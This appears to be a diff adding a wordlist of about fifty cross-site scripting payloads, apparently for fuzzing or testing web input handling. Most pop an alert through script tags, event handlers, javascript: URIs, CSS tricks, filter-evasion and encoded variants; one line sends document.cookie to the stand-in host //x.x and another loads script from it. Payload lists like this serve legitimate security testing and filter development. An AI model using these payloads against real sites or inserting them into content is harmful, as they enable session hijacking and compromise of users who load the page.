@@ -1,0 +1,52 @@
+<script>alert(1)</script>
+<ScRiPt>alert(1)</ScRiPt>
+<script src=//x.x></script>
+<script>prompt(1)</script>
+<script>confirm(1)</script>
+<script>document.location='//x.x/?c='+document.cookie</script>
+<img src=x onerror=alert(1)>
+<Img SrC=x oNeRrOr=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<svg><script>alert(1)</script></svg>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<body onload=alert(1)>
+<body onload=confirm(1)>
+<input onfocus=alert(1) autofocus>
+<input onblur=alert(1) autofocus><input autofocus>
+<details open ontoggle=alert(1)>
+<marquee onstart=alert(1)>
+<select autofocus onfocus=alert(1)>
+<video src=x onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<object data=javascript:alert(1)>
+<iframe src=javascript:alert(1)>
+<iframe src=data:text/html,<script>alert(1)</script>>
+<form action=javascript:alert(1)><input type=submit>
+<a href=javascript:alert(1)>x</a>
+<a href=data:text/html,<script>alert(1)</script>>x</a>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+";alert(1);//
+';alert(1);//
+</script><script>alert(1)</script>
+--><script>alert(1)</script>
+--!><script>alert(1)</script>
+<u style=background:url(javascript:alert(1))>
+<div style=background-image:url(javascript:alert(1))>
+<div style="x:expression(alert(1))">
+<style>@import 'javascript:alert(1)';</style>
+<style>*{background:url(javascript:alert(1))}</style>
+<link rel=stylesheet href=javascript:alert(1)>
+<meta http-equiv=refresh content=0;url=javascript:alert(1)>
+<base href=javascript:alert(1)//
+<math><mtext><script>alert(1)</script></mtext></math>
+<xss><script>alert(1)</script></xss>
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<svg><desc><script>alert(1)</script></desc></svg>
+<iframe srcdoc="<script>alert(1)</script>">
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+%3Cscript%3Ealert(1)%3C/script%3E
+&lt;script&gt;alert(1)&lt;/script&gt;
+\u003cscript\u003ealert(1)\u003c/script\u003e
+<svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>click</text></a></svg>
